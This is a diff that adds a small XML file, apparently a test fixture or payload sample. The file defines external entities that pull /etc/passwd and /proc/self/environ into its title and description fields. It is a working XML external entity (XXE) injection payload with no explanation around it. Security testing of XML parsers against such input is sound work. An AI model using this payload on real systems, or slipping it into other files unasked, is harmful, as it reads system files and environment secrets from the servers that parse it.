@@ -1,0 +1,6 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE r [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  <!ENTITY xxe2 SYSTEM "file:///proc/self/environ">
+]>
+<r><title>&xxe;</title><description>&xxe2;</description></r>
